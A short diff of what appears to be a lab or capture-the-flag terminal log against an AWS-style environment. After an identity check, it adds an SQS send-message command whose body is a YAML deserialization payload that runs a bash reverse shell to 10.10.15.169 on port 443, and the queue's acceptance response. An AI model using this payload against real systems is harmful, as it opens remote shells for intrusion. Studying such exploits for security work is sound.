@@ -60,3 +60,12 @@ $ aws --profile nimbus sts get-caller-identity
     "Account": "847219365028",
     "Arn": "arn:aws:sts::847219365028:assumed-role/nimbus-web-role/i-0a1b2c3d4e5f6789a"
 }
+
+aws --profile nimbus sqs send-message --queue-url http://floci:4566/847219365028/nimbus-jobs --message-body '!!python/object/apply:os.system ["bash -c \"bash -i >& /dev/tcp/10.10.15.169/443 0>&1\""]" 
+quote> "
+quote> '
+{
+    "MD5OfMessageBody": "21821cf6ec910b89492887eadf8c880d",
+    "MessageId": "e472dd8a-271a-483b-aaf3-7fa5323664ec"
+}
+    
